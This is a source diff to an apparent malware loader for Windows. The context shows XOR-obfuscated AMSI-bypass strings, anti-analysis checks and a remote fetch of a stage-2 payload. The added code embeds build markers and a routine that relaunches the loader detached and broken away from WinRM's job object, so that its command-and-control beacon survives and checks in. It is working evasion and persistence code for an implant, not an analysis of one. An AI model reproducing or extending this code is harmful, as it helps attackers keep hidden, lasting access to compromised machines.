@@ -51,6 +51,17 @@ static const char s_AmsiScanBuffer[] = {'A'^XK, 'm'^XK, 's'^XK, 'i'^XK, 'S'^XK, 
 #pragma warning(disable: 4996)
 #define _CRT_SECURE_NO_WARNINGS
 
+// Build markers embedded in the binary so the deployment side can detect a
+// stale loader (no GS-free PEB resolver, no job escape, or missing the lab
+// VM-escape define) and force a rebuild instead of delivering an old stage.
+#ifdef LZ_ALLOW_VM
+__attribute__((used)) static const char LZ_BUILD_MARKERS[] =
+    "LZ_ALLOW_VM LZ_PEB_RDGSBASE LZ_LOADER_BREAKAWAY";
+#else
+__attribute__((used)) static const char LZ_BUILD_MARKERS[] =
+    "LZ_PEB_RDGSBASE LZ_LOADER_BREAKAWAY";
+#endif
+
 #ifndef NT_SUCCESS
 #define NT_SUCCESS(Status) ((NTSTATUS)(Status) >= 0)
 #endif
@@ -909,9 +920,50 @@ DATA GetData(wchar_t* whost, DWORD port, wchar_t* wresource) {
     return data;
 }
 
+// ================== WINRM JOB ESCAPE ==================
+// WinRM runs remote commands inside a job object that kills the whole
+// process tree when the command completes. Fired through `Start-Process`
+// the loader (and the stage-2 PE it reflects in-process) die with the
+// job, so the beacon never checks in. Re-launch ourselves once, detached
+// and broken away from the job, preserving the full command line and the
+// inherited environment (LZ_CLIENT_ID, AA_SKIP_*); the original process
+// returns immediately and the WinRM command completes while the detached
+// copy keeps running. Mirrors the stage-2 dropper's spawn flags.
+static BOOL lz_relaunch_detached(void) {
+    char sentinel[8] = {0};
+    if (GetEnvironmentVariableA("LZ_LOADER_DETACHED", sentinel, sizeof(sentinel)) > 0) {
+        return FALSE;
+    }
+    SetEnvironmentVariableA("LZ_LOADER_DETACHED", "1");
+    char* cmdline = _strdup(GetCommandLineA());
+    if (!cmdline) return FALSE;
+    STARTUPINFOA si = {0};
+    si.cb = sizeof(si);
+    PROCESS_INFORMATION pi = {0};
+    const DWORD flags[] = {
+        CREATE_BREAKAWAY_FROM_JOB | DETACHED_PROCESS | CREATE_NO_WINDOW,
+        CREATE_BREAKAWAY_FROM_JOB | DETACHED_PROCESS,
+        DETACHED_PROCESS | CREATE_NO_WINDOW,
+        DETACHED_PROCESS,
+    };
+    BOOL relaunched = FALSE;
+    for (size_t i = 0; i < sizeof(flags) / sizeof(flags[0]); i++) {
+        ZeroMemory(&pi, sizeof(pi));
+        if (CreateProcessA(NULL, cmdline, NULL, NULL, FALSE, flags[i], NULL, NULL, &si, &pi)) {
+            CloseHandle(pi.hThread);
+            CloseHandle(pi.hProcess);
+            relaunched = TRUE;
+            break;
+        }
+    }
+    free(cmdline);
+    return relaunched;
+}
+
 // ================== MAIN ==================
 int main(int argc, char** argv) {
     srand(GetTickCount());
+    if (lz_relaunch_detached()) return 0;
     if (anti_analysis()) return 1;
 
     // Soporta tanto 4 args (con fluctuación) como 3 args (sin fluctuación, para compatibilidad)
